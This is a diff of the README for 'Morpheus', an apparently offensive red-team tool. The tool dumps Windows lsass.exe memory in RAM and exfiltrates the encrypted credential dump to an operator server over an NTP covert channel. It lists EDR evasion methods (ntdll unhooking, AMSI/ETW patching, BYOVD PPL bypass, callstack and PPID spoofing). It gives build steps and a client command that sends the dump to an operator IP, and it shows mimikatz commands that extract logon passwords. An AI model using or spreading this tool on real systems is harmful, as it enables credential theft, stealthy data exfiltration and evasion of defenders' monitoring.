@@ -1,136 +1,147 @@
-<h1 align="center">Project Morpheus</h1>
+<h1 align="center">Morpheus</h1>
+
+<p align="center">
+  In-memory credential dump &amp; NTP covert channel exfiltration.<br>
+  <b>FOR AUTHORIZED SECURITY TESTING ONLY.</b>
+</p>
+
+---
 
 ## Overview
 
-**Morpheus** is a fully in-RAM Windows memory-dump & exfiltration framework for **`lsass.exe`**, designed to leave zero disk artifacts and blend seamlessly into legitimate NTP network traffic. Unlike tools such as Mimikatz or procdump, Morpheus:
+Morpheus dumps `lsass.exe` memory entirely in RAM (zero disk artifacts) and exfiltrates the compressed, encrypted dump over UDP/123 disguised as legitimate NTP traffic. Designed for red team engagements where traditional tools are detected or blocked.
 
-- Uses **indirect syscalls** (via dynamically loaded Advapi32) to enable **SeDebugPrivilege** without on-disk stubs.
-- Dumps process memory via **`MiniDumpWriteDump`** from **`DbgHelp.dll`**, into a temporary in-RAM buffer.
-- Compresses the dump with **zlib** (in-memory), reducing size and obfuscating entropy.
-- Fragments and **RC4-encrypts** the compressed data, adding per‑packet “skip” offsets derived from the sequence number.
-- Implements **Reed–Solomon FEC** over GF(256) (primitive polynomial 0x11d) with a Vandermonde generator to recover lost fragments.
-- Exfiltrates everything over UDP port 123 as **legitimate NTP requests**, with randomized header fields and decoy traffic to defeat DPI.
+**Key properties:**
+- Zero file on disk -- dump captured via in-memory callback, never touches the filesystem
+- NTP covert channel -- passes DPI, IDS, and firewall inspection as normal time synchronization
+- EDR-aware -- indirect syscalls, ntdll unhooking, ETW/AMSI patching, sleep encryption
+- RFC-compliant -- NTPv4 timestamps, extension fields, NTS-KE cookies (RFC 8915)
+- FEC + retransmission -- survives packet loss over unreliable links
 
----
+## Architecture
 
-## Components
-
-1. **Dumper** (`morpheus.c`):  
-   - **Privilege elevation** via indirect syscall `OpenProcessToken`/`LookupPrivilegeValueW`/`AdjustTokenPrivileges`.  
-   - **Target obfuscation**: `"lsass.exe"` is XOR’d bytewise (key 0x13) in the binary, decoded at runtime.  
-   - **Process enumeration** with `CreateToolhelp32Snapshot` + `Process32FirstW`/`NextW`.  
-   - **In-RAM dump**: calls `MiniDumpWriteDump` → reads the temporary dump file back into memory.  
-   - **Compression**: zlib’s `compress()` → `compressedBuffer`.  
-   - **Fragmentation**: split into `FRAGMENT_SIZE`-byte chunks (default 2 bytes each).  
-   - **RC4 encryption**: per-packet KSA + PRGA, with a **skip** of `(seq*7)%256` for data packets, `(seq*13)%256` for FEC.  
-   - **RFEC**: for each block of `BLOCK_SIZE` fragments, generate parity shards.  
-   - **Decoys**: 1/5 chance per data packet to send a pure NTP decoy (timestamp+fraction only).  
-   - **Inter‑packet jitter**: `Sleep(rand(BASE_DELAY_MIN…BASE_DELAY_MAX))` ms (e.g. 5–20 ms) → high throughput but randomized.  
-   - **NTP header randomization** on each burst:  
-     - **Stratum** ∈ [2…4]  
-     - **Poll** ∈ [6…10]  
-     - **Precision** ∈ [–10…–20]  
-     - **Reference ID**: zero or random (1 in 10)  
-
-2. **Python Receiver** (`server.py`):  
-   - Listens on UDP port 123 (NTP).  
-   - Extracts the 8-byte **Transmit Timestamp** from each 48-byte packet.  
-   - **Deduce “skip”** by trying 0…255 until decrypted high‑word < `total_fragments` (data) or ≥ (FEC).  
-   - Stores data fragments (`seq → 2 bytes`) and FEC shards (`(block, idx) → 2 bytes`).  
-   - **Gauss over GF(256)** to recover missing in each block (pos 0 & pos 1 separately).  
-   - Reassembles and **zlib.decompress()** → writes `dump_memory.bin`.  
-   - Sends UDP feedback on port 124 listing any remaining missing sequences.
-
-3. **PowerShell Receiver** (`server.ps1`):  
-   - Identical logic in PowerShell 7+.  
-   - Uses `.NET` GF(256) tables, RC4, RS decode, zlib via `ZLibStream`/`DeflateStream`.  
-   - `BASE_TIMEOUT = 432000` seconds (5 days) to cover ~4‑5 day exfiltration.
-
----
-
-## How NTP Camouflage Works
-
-```text
-   0                   1                   2                   3
-   0 1 2 3 4 5 6 7 8 9 0 1 2 3 4 5 6 7 8 9 0 1 2 3 4 5 6 7 8 9 0 1
-  +-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+
-  |LI | VN  |Mode |    Stratum     |     Poll      |  Precision   |
-  +-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+
-  |                          Root Delay                           |
-  +-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+
-  |                       Root Dispersion                         |
-  +-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+
-  |                     Reference Identifier                      |
-  +-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+
-  |                   Reference Timestamp (64 bits)               |
-  +-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+
-  |                   Originate Timestamp (64 bits)               |
-  +-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+
-  |                    Receive Timestamp (64 bits)                |
-  +-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+
-  |                    Transmit Timestamp (64 bits)               |
-  +-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+
+```
+ [Target Host]                          [Operator Server]
+ morpheus.exe                           server.py / server.ps1
+      |                                       |
+      | 1. Enable SeDebugPrivilege            |
+      | 2. Open lsass (indirect syscall)      |
+      | 3. MiniDumpWriteDump -> RAM buffer    |
+      | 4. zlib compress                      |
+      | 5. ChaCha20 encrypt + FEC encode      |
+      |                                       |
+      |---- NTP packets (UDP/123) ----------->|
+      |     (data in fractional-second fields) |
+      |                                       |
+      |<---- Retransmit feedback (UDP/124) ---|
+      |                                       |
+      | 6. Sleep-encrypt buffer between sends |
+      '---------------------------------------'
 ```
 
-- **Bytes 0–3**: LI=0, VN=3, Mode=3; Stratum/Poll/Precision randomized.  
-- **Bytes 4–39**: padding/noise.  
-- **Bytes 40–47**: covert payload (header, data, or FEC).
+## Features
 
----
+### Covert Channel
+- **NTPv4 DPI evasion**: realistic epoch timestamps, sequence obfuscation, decoy packets, cover traffic to real NTP servers
+- **Extension fields**: NTS Authenticator + Unique Identifier (RFC 7822), port rotation
+- **ChaCha20 encryption**: 256-bit key, per-fragment nonces derived from sequence number
+- **Reed-Solomon FEC**: GF(256) configurable K/M (default 16+5), handles ~10% loss
+- **Retransmission**: server feedback loop on UDP/124, up to 3 cycles
+- **NTS-KE**: TLS 1.3 handshake for real AEAD cookies (RFC 8915)
+- **Auto-throttle**: adaptive rate limiting, configurable budget per hour
+- **Pool rotation**: multiple `--dest` endpoints, round-robin with jitter
 
-## Installation & Build
+### Operational Profiles
+| Profile | Base delay | Jitter | Burst | Use case |
+|---------|-----------|--------|-------|----------|
+| `ghost` | 2000ms | 500ms | 1 | Long-haul, minimal footprint |
+| `shadow` | 200ms | 100ms | 4 | Balanced speed/stealth (default) |
+| `storm` | 50ms | 20ms | 8 | Fast exfil, noisier |
 
-### PowerShell bootstrap
+### Evasion
+- **Ntdll unhooking** -- clean copy from `\KnownDlls\`, overwrite hooked .text
+- **Indirect syscalls** -- Hell's Gate + Halo's Gate: PEB walk, djb2 hash, SSN extraction, `jmp` to ntdll `syscall;ret` gadget
+- **ETW blind** -- patch `EtwEventWrite` prologue
+- **AMSI bypass** -- patch `AmsiScanBuffer`
+- **String obfuscation** -- all sensitive strings XOR-encoded at compile time
+- **Sleep encryption** -- XOR dump buffer during inter-packet sleeps
+- **EDR thread suspension** -- freeze known EDR threads during dump window
+- **Callstack spoofing** -- threadpool or timer queue callback (randomized)
+- **PPID spoofing** -- optional relaunch as child of explorer.exe
+- **Early cascade** -- re-unhook from fresh suspended thread
+- **Telemetry flood** -- burst benign API calls before sensitive ops
+- **Memory hygiene** -- RW->RX stubs, zero RWX pages
+- **BYOVD** -- RTCore64.sys for PPL bypass on protected targets
 
-```powershell
-Set-ExecutionPolicy Bypass -Scope Process -Force
-./run.ps1
-```
+### Anti-RE
+- Multi-layer anti-debug (IsDebuggerPresent, NtQueryInformationProcess, PEB flags, hardware breakpoints, timing)
+- Thread hiding via NtSetInformationThread
+- Opaque predicates, junk functions, decoy strings
 
-### Python Receiver
+## Build
+
+**Requirements**: `x86_64-w64-mingw32-gcc`, `libz-mingw-w64-dev`
 
 ```bash
-chmod +x server.py
-python3 server.py
+# Debian/Ubuntu
+apt install gcc-mingw-w64-x86-64 libz-mingw-w64-dev
+
+make
 ```
-
-### PowerShell Receiver
-
-```powershell
-.\server.ps1
-```
-
----
 
 ## Usage
 
-```powershell
-# Dumper
-.\memdump.exe
+### Client
+
+```
+morpheus.exe <server_ip> <port> <key> [profile] [options]
+
+Options:
+  --driver <path>   RTCore64.sys path for PPL bypass
+  --no-byovd        Skip PPL bypass
+  --no-nts          Skip NTS-KE handshake
+  --dest <ip:port>  Additional destination (repeatable)
+  --budget <N>      Packets/hour cap (0 = unlimited)
+  --spoof-ppid      Relaunch with spoofed parent process
 ```
 
 ```bash
-# Python Receiver
-./server.py
+# Generate key
+openssl rand -hex 32
+
+# Run
+morpheus.exe 10.0.0.5 123 <64-hex-key> shadow
 ```
 
-```powershell
-# PS Receiver
+### Server
+
+```bash
+# Python
+python3 server.py
+
+# PowerShell
 .\server.ps1
 ```
 
----
+Output: `dump_memory.bin`
 
-## Post-Processing with Mimikatz
+### Post-processing
 
-```powershell
-sekurlsa::minidump dump_memory.bin
-sekurlsa::logonpasswords
+```
+mimikatz # sekurlsa::minidump dump_memory.bin
+mimikatz # sekurlsa::logonpasswords
 ```
 
----
+## Files
 
-## Legal Notice
+| File | Description |
+|------|-------------|
+| `morpheus.c` | Client -- dump, encrypt, exfiltrate |
+| `byovd.h` | BYOVD PPL bypass (RTCore64.sys) |
+| `server.py` | Python receiver + NTS-KE server |
+| `server.ps1` | PowerShell receiver |
+| `Makefile` | Cross-compile from Linux |
 
-**FOR AUTHORIZED TESTING ONLY.**  
-Unauthorized use is illegal and unethical.
+## Legal
+
+**This tool is provided for authorized penetration testing and security research only.** Unauthorized access to computer systems is illegal. The authors assume no liability for misuse. Always obtain written authorization before testing.
